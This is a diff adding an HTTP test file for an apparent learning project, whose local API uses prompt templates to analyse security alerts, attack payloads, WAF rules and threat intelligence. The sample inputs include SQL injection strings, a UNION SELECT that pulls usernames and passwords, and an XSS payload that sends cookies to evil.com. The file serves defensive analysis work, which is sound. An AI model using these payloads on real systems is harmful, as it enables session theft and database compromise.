@@ -1,0 +1,119 @@
+### ===========================================
+### 第2周：提示词工程测试接口
+### ===========================================
+
+### 1. 查看所有可用的prompt模板
+GET http://localhost:8080/api/prompt/templates
+
+
+### 2. 测试告警分析模板（最常用）
+POST http://localhost:8080/api/prompt/test
+Content-Type: application/json
+
+{
+  "template": "alert_analysis",
+  "input": "2024-01-15 10:23:45 [WAF] SQL Injection detected from 192.168.1.100: GET /api/user?id=1' OR '1'='1 -- HTTP/1.1 200"
+}
+
+
+### 3. 测试XSS告警分析
+POST http://localhost:8080/api/prompt/test
+Content-Type: application/json
+
+{
+  "template": "alert_analysis",
+  "input": "2024-01-15 14:30:00 [WAF] XSS Attack detected from 172.16.0.55: POST /api/comment body=<script>document.location='http://evil.com/steal?cookie='+document.cookie</script>"
+}
+
+
+### 4. 测试暴力破解告警
+POST http://localhost:8080/api/prompt/test
+Content-Type: application/json
+
+{
+  "template": "alert_analysis",
+  "input": "2024-01-16 09:10:22 [Firewall] Multiple failed SSH login attempts: 45 attempts from 203.0.113.50 to 10.0.0.1:22 in 5 minutes"
+}
+
+
+### 5. 测试攻击payload分析
+POST http://localhost:8080/api/prompt/test
+Content-Type: application/json
+
+{
+  "template": "payload_analysis",
+  "input": "1' UNION SELECT username, password FROM users --"
+}
+
+
+### 6. 测试WAF规则生成
+POST http://localhost:8080/api/prompt/test
+Content-Type: application/json
+
+{
+  "template": "waf_rule",
+  "input": "' OR 1=1 --"
+}
+
+
+### 7. 测试日志摘要
+POST http://localhost:8080/api/prompt/test
+Content-Type: application/json
+
+{
+  "template": "log_summary",
+  "input": "2024-01-15 10:23:45 [WAF] SQL Injection detected from 192.168.1.100: GET /api/user?id=1%27%20OR%20%271%27%3D%271%20-- HTTP/1.1 200 Response: 200 Body: {\"users\":[{\"id\":1,\"username\":\"admin\",\"password\":\"5f4dcc3b5aa765d61d8327deb882cf99\"}]} SourcePort: 54321 UserAgent: Mozilla/5.0"
+}
+
+
+### 8. 测试威胁情报提取
+POST http://localhost:8080/api/prompt/test
+Content-Type: application/json
+
+{
+  "template": "threat_intel",
+  "input": "安全研究人员发现，APT28组织（又名Fancy Bear）近期利用CVE-2024-1234漏洞攻击欧洲政府机构。攻击者通过钓鱼邮件投递恶意文档，C2服务器地址为185.100.87.41和malware-c2.example.com。恶意文件SHA256为a1b2c3d4e5f6...。该攻击活动被命名为Operation Storm。"
+}
+
+
+### 9. 测试告警去重判断
+POST http://localhost:8080/api/prompt/test
+Content-Type: application/json
+
+{
+  "template": "dedup_judge",
+  "input": "告警1：2024-01-15 10:23:45 [WAF] SQL Injection from 192.168.1.100: GET /api/user?id=1' OR '1'='1 --\n告警2：2024-01-15 10:24:12 [WAF] SQL Injection from 192.168.1.100: GET /api/user?id=1' UNION SELECT * FROM users --"
+}
+
+
+### 10. 对比Zero-shot vs Few-shot（重要！看效果差异）
+POST http://localhost:8080/api/prompt/compare
+Content-Type: application/json
+
+{
+  "input": "[HIDS] File integrity change detected: /etc/passwd modified by process /usr/bin/python3, user=www-data"
+}
+
+
+### ===========================================
+### 第1周的接口（回顾测试）
+### ===========================================
+
+### 健康检查
+GET http://localhost:8080/api/alert/health
+
+### 同步分析告警
+POST http://localhost:8080/api/alert/analyze
+Content-Type: application/json
+
+{
+  "alertContent": "2024-01-15 10:23:45 [WAF] SQL Injection detected from 192.168.1.100: GET /api/user?id=1' OR '1'='1 -- HTTP/1.1 200"
+}
+
+### 通用对话
+POST http://localhost:8080/api/alert/chat
+Content-Type: application/json
+
+{
+  "message": "什么是SQL注入？用一句话解释"
+}
